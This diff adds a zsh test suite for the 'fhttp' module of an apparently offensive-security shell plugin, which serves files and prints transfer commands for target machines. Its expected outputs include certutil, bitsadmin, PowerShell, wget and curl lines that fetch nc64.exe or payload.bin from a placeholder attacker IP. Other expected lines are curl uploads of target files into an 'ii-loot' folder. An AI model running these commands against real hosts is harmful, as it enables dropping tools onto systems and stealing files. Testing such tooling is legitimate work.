@@ -1,0 +1,452 @@
+#!/usr/bin/env zsh
+set -eu
+
+root="${0:A:h:h:h}"
+tmp_dir="$(mktemp -d)"
+socket="${tmp_dir}/tmux.sock"
+trap 'tmux -S "$socket" kill-server 2>/dev/null || true; command rm -rf -- "$tmp_dir"' EXIT
+mkdir -p "${tmp_dir}/bin" "${tmp_dir}/www/sub" "${tmp_dir}/state/fhttp"
+
+print -r -- 'fake-exe-content' >"${tmp_dir}/www/nc64.exe"
+print -r -- 'payload-content' >"${tmp_dir}/www/sub/payload.bin"
+
+# Fake python3: port-check mode (-c CODE PORT) honors II_FHC_FREE_PORTS and
+# II_FHC_DENIED_PORTS; http.server mode logs its arguments.
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'if [ "$1" = "-c" ]; then' \
+  '  port="$3"' \
+  '  case " ${II_FHC_FREE_PORTS:-} " in *" $port "*) exit 0 ;; esac' \
+  '  case " ${II_FHC_DENIED_PORTS:-} " in *" $port "*) exit 3 ;; esac' \
+  '  exit 2' \
+  'fi' \
+  'printf "%s\n" "$*" >>"${II_FHC_SERVER_LOG:-/dev/null}"' \
+  'exit 0' \
+  >"${tmp_dir}/bin/python3"
+chmod +x "${tmp_dir}/bin/python3"
+
+# Fake fzf: with --expect it emits ACTION then the selected line (picker
+# modes); without --expect it emits only the line (plain accept, as used by
+# the dir picker). The selection is II_TEST_SELECT or, when set, one pattern
+# per call queued in II_PICK_FZF_SELECT_FILE. Actions can be queued one per
+# call in II_PICK_FZF_ACTIONS_FILE ("quit" exits 1 like Esc does). Patterns
+# match against the entry list on stdin; the first matching line wins.
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'printf "%s\n" "$@" >"$II_FZF_ARGS_LOG"' \
+  'expect=0' \
+  'for a in "$@"; do case "$a" in --expect=*) expect=1 ;; esac; done' \
+  'if [ -n "${II_PICK_FZF_ACTIONS_FILE:-}" ] && [ -f "$II_PICK_FZF_ACTIONS_FILE" ]; then' \
+  '  action="$(head -n 1 -- "$II_PICK_FZF_ACTIONS_FILE")"' \
+  '  tail -n +2 -- "$II_PICK_FZF_ACTIONS_FILE" >"$II_PICK_FZF_ACTIONS_FILE.next"' \
+  '  mv -- "$II_PICK_FZF_ACTIONS_FILE.next" "$II_PICK_FZF_ACTIONS_FILE"' \
+  'else' \
+  '  action="${II_TEST_ACTION:-enter}"' \
+  'fi' \
+  '[ "$action" = "quit" ] && exit 1' \
+  's="${II_TEST_SELECT:-}"' \
+  'if [ -n "${II_PICK_FZF_SELECT_FILE:-}" ] && [ -f "$II_PICK_FZF_SELECT_FILE" ]; then' \
+  '  s="$(head -n 1 -- "$II_PICK_FZF_SELECT_FILE")"' \
+  '  tail -n +2 -- "$II_PICK_FZF_SELECT_FILE" >"$II_PICK_FZF_SELECT_FILE.next"' \
+  '  mv -- "$II_PICK_FZF_SELECT_FILE.next" "$II_PICK_FZF_SELECT_FILE"' \
+  'fi' \
+  'line="$(awk -v s="$s" "index(\$0, s) { print; exit }")"' \
+  'if [ "$expect" = "1" ]; then printf "%s\n%s\n" "$action" "$line"; else printf "%s\n" "$line"; fi' \
+  >"${tmp_dir}/bin/fzf"
+chmod +x "${tmp_dir}/bin/fzf"
+
+# Fake editor: appends a marker to the (single) line so the i (edit) action is
+# observable in the copied text.
+print -rl -- '#!/usr/bin/env sh' 'sed -i "1s/$/ # edited/" "$1"' 'exit 0' \
+  >"${tmp_dir}/bin/editor"
+chmod +x "${tmp_dir}/bin/editor"
+
+# Fake uploadserver: logs its arguments (port, --bind, --directory) and exits.
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'printf "%s\n" "$*" >>"${II_FHC_US_LOG:-/dev/null}"' \
+  'exit 0' \
+  >"${tmp_dir}/bin/uploadserver"
+chmod +x "${tmp_dir}/bin/uploadserver"
+
+export PATH="${tmp_dir}/bin:${PATH}"
+export II_CONFIG_FILE=/dev/null
+export II_COLOR=never
+export NO_COLOR=1
+export II_MODULE_DIR="${root}/src/module"
+export II_PICK_STATE_DIR="${tmp_dir}/state"
+export II_FHC_SERVER_LOG="${tmp_dir}/server.log"
+export II_FHC_US_LOG="${tmp_dir}/us.log"
+export II_FZF_ARGS_LOG="${tmp_dir}/fzf.args"
+export lhost=192.0.2.10
+source "${root}/src/zsh/ii.plugin.zsh"
+
+# 1. Basic cmd upload: default rdir %TEMP%, first scanned port (81) free,
+#    server args logged.
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t1.out"
+grep -Fx '[ Windows ]' "${tmp_dir}/t1.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t1.out"
+grep -Fx "powershell.exe -NoProfile -Command \"Invoke-WebRequest -UseBasicParsing -Uri 'http://192.0.2.10:81/nc64.exe' -OutFile '%TEMP%\\nc64.exe'\"" "${tmp_dir}/t1.out"
+grep -Fx "serving ${tmp_dir}/www on 0.0.0.0:81 (Ctrl-C to stop)" "${tmp_dir}/t1.out"
+grep -F '81 --bind 0.0.0.0 --directory' "${tmp_dir}/server.log"
+
+# 2. Port scan falls through occupied ports to the first free one.
+II_FHC_FREE_PORTS='84' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t2.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:84/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t2.out"
+
+# 3. All ports occupied fails with the reason list.
+set +e
+II_FHC_FREE_PORTS='' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t3.out" 2>"${tmp_dir}/t3.err"
+t3_status=$?
+set -e
+[[ "$t3_status" == 1 ]]
+grep -Fx 'ii: fhttp: no free port in 81-91 (81 in use, 82 in use, 83 in use, 84 in use, 85 in use, 86 in use, 87 in use, 88 in use, 89 in use, 90 in use, 91 in use)' "${tmp_dir}/t3.err"
+
+# 4. Explicit lport wins; explicit lport in use fails without fallback.
+II_FHC_FREE_PORTS='443' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" --lport 443 >"${tmp_dir}/t4.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:443/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t4.out"
+set +e
+II_FHC_FREE_PORTS='' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" --lport 80 >"${tmp_dir}/t4b.out" 2>"${tmp_dir}/t4b.err"
+t4b_status=$?
+set -e
+[[ "$t4b_status" == 1 ]]
+grep -Fx 'ii: fhttp: port 80 is already in use' "${tmp_dir}/t4b.err"
+
+# 5. Powershell candidates default rdir to $env:temp with a PS-expanding quote.
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os win --shell powershell \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t5.out"
+grep -Fx '[ Windows ]' "${tmp_dir}/t5.out"
+grep -Fx "Invoke-WebRequest -UseBasicParsing -Uri 'http://192.0.2.10:81/nc64.exe' -OutFile \"\$env:temp\\nc64.exe\"" "${tmp_dir}/t5.out"
+
+# 6. Bash candidates default rdir to /tmp with forward slashes.
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os lin --shell bash \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t6.out"
+grep -Fx '[ Linux ]' "${tmp_dir}/t6.out"
+grep -Fx "wget \"http://192.0.2.10:81/nc64.exe\" -O \"/tmp/nc64.exe\"" "${tmp_dir}/t6.out"
+grep -Fx "curl -L \"http://192.0.2.10:81/nc64.exe\" -o \"/tmp/nc64.exe\"" "${tmp_dir}/t6.out"
+
+# 7. Missing lhost fails before any port work.
+unset lhost
+set +e
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t7.out" 2>"${tmp_dir}/t7.err"
+t7_status=$?
+set -e
+[[ "$t7_status" == 1 ]]
+grep -Fx 'ii: fhttp: lhost is not set; use ii s lhost <ip>' "${tmp_dir}/t7.err"
+
+# 8. lhost falls back to the live tmux session value.
+tmux -f /dev/null -S "$socket" new-session -d -s fhc 'sleep 30'
+tmux -S "$socket" set-environment ii_lhost tmux-ip
+export TMUX="${socket},1,0"
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t8.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://tmux-ip:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t8.out"
+unset TMUX
+export lhost=192.0.2.10
+
+# 9. Missing lfile prompts for a path; the typed answer is used as-is, and the
+#    port probe ran before the prompt (85 chosen from FREE_PORTS). Prompt lines:
+#    lfile path, rdir-default confirm (Enter keeps defaults), pick-path (all).
+II_FHC_FREE_PORTS='85' II_PICK_PROMPTS="${tmp_dir}/www/nc64.exe"$'\n\n\n' \
+  ii m fhttp upload --os win --shell cmd >"${tmp_dir}/t9.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:85/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t9.out"
+grep -Fx "serving ${tmp_dir}/www on 0.0.0.0:85 (Ctrl-C to stop)" "${tmp_dir}/t9.out"
+
+# 10. Empty lfile answer opens the dir picker from $PWD; Enter on a file
+#     selects it and serves that directory.
+cd "${tmp_dir}/www"
+printf 'nc64\n' >"${tmp_dir}/pick.sel10"
+II_FHC_FREE_PORTS='83' II_PICK_PROMPTS=$'\n\n\n' \
+  II_PICK_FZF_SELECT_FILE="${tmp_dir}/pick.sel10" \
+  ii m fhttp upload --os win --shell cmd >"${tmp_dir}/t10.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:83/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t10.out"
+grep -Fx "serving ${tmp_dir}/www on 0.0.0.0:83 (Ctrl-C to stop)" "${tmp_dir}/t10.out"
+
+# 11. Dir picker descent: Enter on sub/ then on payload.bin serves the subdir.
+printf '%s\n' 'sub/' 'payload' >"${tmp_dir}/pick.sel11"
+II_FHC_FREE_PORTS='82' II_PICK_PROMPTS=$'\n\n\n' \
+  II_PICK_FZF_SELECT_FILE="${tmp_dir}/pick.sel11" \
+  ii m fhttp upload --os win --shell cmd >"${tmp_dir}/t11.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:82/payload.bin\" \"%TEMP%\\payload.bin\"" "${tmp_dir}/t11.out"
+grep -Fx "serving ${tmp_dir}/www/sub on 0.0.0.0:82 (Ctrl-C to stop)" "${tmp_dir}/t11.out"
+
+# Download tests run from the tmp dir so the default ii-loot landing stays local.
+cd "${tmp_dir}"
+
+# 12. Basic cmd download: curl.exe -F command, lands in $PWD/ii-loot (created).
+II_FHC_FREE_PORTS='81' ii m fhttp download --os win --shell cmd \
+  --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d1.out"
+grep -Fx '[ Windows ]' "${tmp_dir}/d1.out"
+grep -Fx "curl.exe -F \"files=@%TEMP%\\nc64.exe\" \"http://192.0.2.10:81/upload\"" "${tmp_dir}/d1.out"
+grep -Fx "receiving nc64.exe into ${tmp_dir}/ii-loot on 0.0.0.0:81; collisions auto-rename to \"<name> (N).ext\"; Ctrl-C to stop" "${tmp_dir}/d1.out"
+[[ -d "${tmp_dir}/ii-loot" ]]
+grep -Fx "81 --bind 0.0.0.0 --directory ${tmp_dir}/ii-loot" "${tmp_dir}/us.log"
+
+# 13. Download port scan falls through occupied ports to the first free one.
+II_FHC_FREE_PORTS='84' ii m fhttp download --os win --shell cmd \
+  --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d2.out"
+grep -Fx "curl.exe -F \"files=@%TEMP%\\nc64.exe\" \"http://192.0.2.10:84/upload\"" "${tmp_dir}/d2.out"
+
+# 14. Download explicit lport in use fails without fallback.
+set +e
+II_FHC_FREE_PORTS='' ii m fhttp download --os win --shell cmd \
+  --rfile '%TEMP%\nc64.exe' --lport 80 >"${tmp_dir}/d3.out" 2>"${tmp_dir}/d3.err"
+d3_status=$?
+set -e
+[[ "$d3_status" == 1 ]]
+grep -Fx 'ii: fhttp: port 80 is already in use' "${tmp_dir}/d3.err"
+
+# 15. Download bare rfile joins the bash default dir (/tmp).
+II_FHC_FREE_PORTS='81' ii m fhttp download --os lin --shell bash \
+  --rfile nc64.exe >"${tmp_dir}/d4.out"
+grep -Fx "curl -F \"files=@/tmp/nc64.exe\" \"http://192.0.2.10:81/upload\"" "${tmp_dir}/d4.out"
+
+# 16. Download bare rfile joins the powershell default dir ($env:temp).
+II_FHC_FREE_PORTS='81' ii m fhttp download --os win --shell powershell \
+  --rfile nc64.exe >"${tmp_dir}/d5.out"
+grep -Fx "curl.exe -F \"files=@\$env:temp\\nc64.exe\" \"http://192.0.2.10:81/upload\"" "${tmp_dir}/d5.out"
+
+# 17. Download missing rfile fails with a hint (status 1).
+set +e
+II_FHC_FREE_PORTS='81' ii m fhttp download --os win --shell cmd >"${tmp_dir}/d6.out" 2>"${tmp_dir}/d6.err"
+d6_status=$?
+set -e
+[[ "$d6_status" == 1 ]]
+grep -Fx 'ii: fhttp: rfile is required (target file path); use --rfile PATH' "${tmp_dir}/d6.err"
+
+# 18. Download missing lhost fails before any port work.
+unset lhost
+set +e
+II_FHC_FREE_PORTS='81' ii m fhttp download --os win --shell cmd \
+  --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d7.out" 2>"${tmp_dir}/d7.err"
+d7_status=$?
+set -e
+[[ "$d7_status" == 1 ]]
+grep -Fx 'ii: fhttp: lhost is not set; use ii s lhost <ip>' "${tmp_dir}/d7.err"
+export lhost=192.0.2.10
+
+# 19. Download fails cleanly when uploadserver is absent (python3 still present).
+mkdir -p "${tmp_dir}/bin-nous" "${tmp_dir}/fakehome"
+cp "${tmp_dir}/bin/python3" "${tmp_dir}/bin-nous/python3"
+sys_path="${PATH#"${tmp_dir}/bin":}"
+set +e
+(
+  export PATH="${tmp_dir}/bin-nous:${sys_path}"
+  export HOME="${tmp_dir}/fakehome"
+  II_FHC_FREE_PORTS='81' ii m fhttp download --os win --shell cmd \
+    --rfile '%TEMP%\nc64.exe' >"${tmp_dir}/d8.out" 2>"${tmp_dir}/d8.err"
+)
+d8_status=$?
+set -e
+[[ "$d8_status" == 1 ]]
+grep -Fx 'ii: fhttp: required command not found: uploadserver' "${tmp_dir}/d8.err"
+
+# 20. No subcommand prints module usage (both directions); unknown options fail with status 2.
+ii m fhttp >"${tmp_dir}/t13.out"
+grep -Fx 'usage: ii m fhttp upload   [--os win|lin] [--shell KW] [--lfile PATH] [--rdir DIR] [--lport N] [--pic|-pc [KEYWORD]]' "${tmp_dir}/t13.out"
+grep -Fx '       ii m fhttp download [--os win|lin] [--shell KW] [--rfile PATH] [--ldir DIR] [--lport N] [--pic|-pc [KEYWORD]]' "${tmp_dir}/t13.out"
+set +e
+ii m fhttp upload --os win --shell cmd --bogus >"${tmp_dir}/t14.out" 2>"${tmp_dir}/t14.err"
+t14_status=$?
+set -e
+[[ "$t14_status" == 2 ]]
+grep -Fx 'ii: fhttp: unknown upload option: --bogus' "${tmp_dir}/t14.err"
+
+# 21. Explicit --ldir overrides the ii-loot default landing dir.
+II_FHC_FREE_PORTS='81' ii m fhttp download --os win --shell cmd \
+  --rfile '%TEMP%\nc64.exe' --ldir "${tmp_dir}/custom-loot" >"${tmp_dir}/d9.out"
+grep -Fx "receiving nc64.exe into ${tmp_dir}/custom-loot on 0.0.0.0:81; collisions auto-rename to \"<name> (N).ext\"; Ctrl-C to stop" "${tmp_dir}/d9.out"
+[[ -d "${tmp_dir}/custom-loot" ]]
+grep -Fx "81 --bind 0.0.0.0 --directory ${tmp_dir}/custom-loot" "${tmp_dir}/us.log"
+
+# 22. Absolute rfile is used verbatim (no default-dir join, no confirm).
+II_FHC_FREE_PORTS='81' ii m fhttp download --os lin --shell bash \
+  --rfile /tmp/report.exe >"${tmp_dir}/d10.out"
+grep -Fx "curl -F \"files=@/tmp/report.exe\" \"http://192.0.2.10:81/upload\"" "${tmp_dir}/d10.out"
+
+# 23. --pic single match copies directly; clipboard gets the target command and
+# the rendered variables are reported.
+II_FHC_FREE_PORTS='81' II_CLIP_CMD="cat > ${tmp_dir}/c23" \
+  ii m fhttp upload --os win --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic certutil \
+  >"${tmp_dir}/p23.out" 2>"${tmp_dir}/p23.err"
+[[ ! -s "${tmp_dir}/p23.err" ]]
+grep -Fx 'rendered file=%TEMP%\nc64.exe url=http://192.0.2.10:81/nc64.exe' "${tmp_dir}/p23.out"
+grep -Fx 'copied win/cmd/certutil to clipboard' "${tmp_dir}/p23.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c23"
+
+# 24. --pic keyword with no match errors (status 2).
+set +e
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os win --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" --pic zzz >"${tmp_dir}/p24.out" 2>"${tmp_dir}/p24.err"
+p24_status=$?
+set -e
+[[ "$p24_status" == 2 ]]
+grep -Fx "ii: fhttp: no transfer method matches 'zzz'" "${tmp_dir}/p24.err"
+
+# 25. --pic without keyword and >1 method opens the picker; selection is copied.
+II_FHC_FREE_PORTS='81' II_TEST_SELECT='bitsadmin' II_CLIP_CMD="cat > ${tmp_dir}/c25" \
+  ii m fhttp upload --os win --shell cmd --lfile "${tmp_dir}/www/nc64.exe" --pic \
+  >"${tmp_dir}/p25.out" 2>"${tmp_dir}/p25.err"
+[[ ! -s "${tmp_dir}/p25.err" ]]
+grep -Fx 'copied win/cmd/bitsadmin to clipboard' "${tmp_dir}/p25.out"
+grep -Fx "bitsadmin.exe /transfer ii-download /download /priority normal \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c25"
+
+# 26. -pc alias: single match copies directly without the TUI.
+II_FHC_FREE_PORTS='81' II_CLIP_CMD="cat > ${tmp_dir}/c26" \
+  ii m fhttp upload --os win --shell cmd --lfile "${tmp_dir}/www/nc64.exe" -pc bitsadmin \
+  >"${tmp_dir}/p26.out" 2>"${tmp_dir}/p26.err"
+[[ ! -s "${tmp_dir}/p26.err" ]]
+grep -Fx 'copied win/cmd/bitsadmin to clipboard' "${tmp_dir}/p26.out"
+grep -Fx "bitsadmin.exe /transfer ii-download /download /priority normal \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c26"
+
+# 27. Keyword matches a path segment (powershell-iwr) and renders the wrapper cmd.
+II_FHC_FREE_PORTS='81' II_CLIP_CMD="cat > ${tmp_dir}/c27" \
+  ii m fhttp upload --os win --shell cmd --lfile "${tmp_dir}/www/nc64.exe" -pc powershell-iwr \
+  >"${tmp_dir}/p27.out" 2>"${tmp_dir}/p27.err"
+[[ ! -s "${tmp_dir}/p27.err" ]]
+grep -Fx 'copied win/cmd/powershell-iwr to clipboard' "${tmp_dir}/p27.out"
+grep -Fx "powershell.exe -NoProfile -Command \"Invoke-WebRequest -UseBasicParsing -Uri 'http://192.0.2.10:81/nc64.exe' -OutFile '%TEMP%\\nc64.exe'\"" "${tmp_dir}/c27"
+
+# 28. Missing --os in a non-interactive shell fails with status 2 and a hint.
+set +e
+II_FHC_FREE_PORTS='81' ii m fhttp upload \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t28.out" 2>"${tmp_dir}/t28.err"
+t28_status=$?
+set -e
+[[ "$t28_status" == 2 ]]
+grep -Fx 'ii: fhttp: --os is required in non-interactive shells' "${tmp_dir}/t28.err"
+
+# 29. Invalid --os value fails with status 2.
+set +e
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os mac \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t29.out" 2>"${tmp_dir}/t29.err"
+t29_status=$?
+set -e
+[[ "$t29_status" == 2 ]]
+grep -Fx 'ii: fhttp: unsupported os: mac (use win or lin)' "${tmp_dir}/t29.err"
+
+# 30. Interactive os prompt (II_PICK_PROMPTS) + empty pick-path line prints all
+# candidates for the os, each with its own shell's default rdir.
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\n\n' \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t30.out"
+grep -Fx '[ Windows ]' "${tmp_dir}/t30.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t30.out"
+grep -Fx "Invoke-WebRequest -UseBasicParsing -Uri 'http://192.0.2.10:81/nc64.exe' -OutFile \"\$env:temp\\nc64.exe\"" "${tmp_dir}/t30.out"
+[[ "$(grep -cE '^(bitsadmin|certutil|curl|powershell|wget|Invoke)' "${tmp_dir}/t30.out")" == 7 ]]
+
+# 31. Pick-path keyword with several matches prints only the matches.
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\ncurl\n' \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t31.out"
+[[ "$(grep -c '^curl' "${tmp_dir}/t31.out")" == 2 ]]
+[[ "$(grep -c 'certutil' "${tmp_dir}/t31.out")" != 1 ]]
+
+# 32. Pick-path keyword with exactly one match renders, reports the variables
+# and copies to the clipboard (no TUI).
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\ncertutil\n' \
+  II_CLIP_CMD="cat > ${tmp_dir}/c32" \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t32.out"
+grep -Fx 'rendered file=%TEMP%\nc64.exe url=http://192.0.2.10:81/nc64.exe' "${tmp_dir}/t32.out"
+grep -Fx 'copied win/cmd/certutil to clipboard' "${tmp_dir}/t32.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c32"
+
+# 33. Pick-path keyword with no match errors (status 2).
+set +e
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\nzzz\n' \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t33.out" 2>"${tmp_dir}/t33.err"
+t33_status=$?
+set -e
+[[ "$t33_status" == 2 ]]
+grep -Fx "ii: fhttp: no transfer method matches 'zzz'" "${tmp_dir}/t33.err"
+
+# 34. Pick-path y opens the command picker; Enter prints only the selection.
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\ny\n' II_TEST_SELECT='bitsadmin' \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t34.out"
+grep -Fx "bitsadmin.exe /transfer ii-download /download /priority normal \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t34.out"
+[[ "$(grep -cE '^(bitsadmin|certutil|curl|powershell|wget|Invoke)' "${tmp_dir}/t34.out")" == 1 ]]
+
+# 35. Pick-path y with the y action copies the selection to the clipboard.
+printf 'y\n' >"${tmp_dir}/fzf.actions35"
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\ny\n' \
+  II_TEST_SELECT='certutil' II_PICK_FZF_ACTIONS_FILE="${tmp_dir}/fzf.actions35" \
+  II_CLIP_CMD="cat > ${tmp_dir}/c35" \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t35.out"
+grep -Fx 'copied win/cmd/certutil to clipboard' "${tmp_dir}/t35.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/c35"
+
+# 36. Pick-path KW y narrows the picker to the keyword matches first.
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\ncurl y\n' \
+  II_TEST_SELECT='win/powershell/curl' \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t36.out"
+grep -Fx "curl.exe -L \"http://192.0.2.10:81/nc64.exe\" -o \"\$env:temp\\nc64.exe\"" "${tmp_dir}/t36.out"
+[[ "$(grep -cE '^(bitsadmin|certutil|curl|powershell|wget|Invoke)' "${tmp_dir}/t36.out")" == 1 ]]
+
+# 37. Pick-path y with the i action edits in $EDITOR, then copies the result.
+printf 'i\n' >"${tmp_dir}/fzf.actions37"
+II_FHC_FREE_PORTS='81' II_PICK_PROMPTS=$'win\n\ny\n' \
+  II_TEST_SELECT='certutil' II_PICK_FZF_ACTIONS_FILE="${tmp_dir}/fzf.actions37" \
+  II_PICK_EDITOR="${tmp_dir}/bin/editor" II_CLIP_CMD="cat > ${tmp_dir}/c37" \
+  ii m fhttp upload --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t37.out"
+grep -Fx 'copied win/cmd/certutil to clipboard' "${tmp_dir}/t37.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:81/nc64.exe\" \"%TEMP%\\nc64.exe\" # edited" "${tmp_dir}/c37"
+
+# 38. --shell is a fuzz keyword over the os/shell/method path; iwr matches both
+# the cmd wrapper and the pure powershell entry.
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os win --shell iwr \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t38.out"
+[[ "$(grep -c 'Invoke-WebRequest' "${tmp_dir}/t38.out")" == 2 ]]
+[[ "$(grep -c 'certutil' "${tmp_dir}/t38.out")" != 1 ]]
+
+# 39. --shell keyword with no match for the os errors (status 2).
+set +e
+II_FHC_FREE_PORTS='81' ii m fhttp upload --os lin --shell certutil \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t39.out" 2>"${tmp_dir}/t39.err"
+t39_status=$?
+set -e
+[[ "$t39_status" == 2 ]]
+grep -Fx "ii: fhttp: no transfer methods match 'certutil' for lin" "${tmp_dir}/t39.err"
+
+# 40. Dir picker '../' climbs back to the start dir and selects a parent file.
+cd "${tmp_dir}/www"
+printf '%s\n' 'sub/' '..' 'nc64' >"${tmp_dir}/pick.sel40"
+II_FHC_FREE_PORTS='87' II_PICK_PROMPTS=$'\n\n\n' \
+  II_PICK_FZF_SELECT_FILE="${tmp_dir}/pick.sel40" \
+  ii m fhttp upload --os win --shell cmd >"${tmp_dir}/t40.out"
+grep -Fx "certutil.exe -urlcache -split -f \"http://192.0.2.10:87/nc64.exe\" \"%TEMP%\\nc64.exe\"" "${tmp_dir}/t40.out"
+grep -Fx "serving ${tmp_dir}/www on 0.0.0.0:87 (Ctrl-C to stop)" "${tmp_dir}/t40.out"
+
+# 41. Esc in the dir picker aborts with status 1 and nothing else is printed.
+printf 'quit\n' >"${tmp_dir}/fzf.actions41"
+set +e
+II_FHC_FREE_PORTS='86' II_PICK_PROMPTS=$'\n' \
+  II_PICK_FZF_ACTIONS_FILE="${tmp_dir}/fzf.actions41" \
+  ii m fhttp upload --os win --shell cmd >"${tmp_dir}/t41.out" 2>"${tmp_dir}/t41.err"
+t41_status=$?
+set -e
+[[ "$t41_status" == 1 ]]
+grep -Fx 'ii: fhttp: no file selected' "${tmp_dir}/t41.err"
+[[ ! -s "${tmp_dir}/t41.out" ]]
+
+# 42. Typed lfile path that is not a regular file fails with status 1.
+set +e
+II_FHC_FREE_PORTS='86' II_PICK_PROMPTS='/no/such/file' \
+  ii m fhttp upload --os win --shell cmd >"${tmp_dir}/t42.out" 2>"${tmp_dir}/t42.err"
+t42_status=$?
+set -e
+[[ "$t42_status" == 1 ]]
+grep -Fx 'ii: fhttp: lfile is not a regular file: /no/such/file' "${tmp_dir}/t42.err"
+
+# 43. Fully bare upload (no flags): port probe -> lfile prompt -> os prompt ->
+#     rdir confirm -> pick-path keyword, in that order; the probed port (91)
+#     shows up in every rendered command.
+II_FHC_FREE_PORTS='91' II_PICK_PROMPTS="${tmp_dir}/www/nc64.exe"$'\nwin\n\ncurl\n' \
+  ii m fhttp upload >"${tmp_dir}/t43.out"
+[[ "$(grep -c '^curl' "${tmp_dir}/t43.out")" == 2 ]]
+[[ "$(grep -c 'http://192.0.2.10:91/nc64.exe' "${tmp_dir}/t43.out")" == 2 ]]
+
+print 'fhttp contract passed'
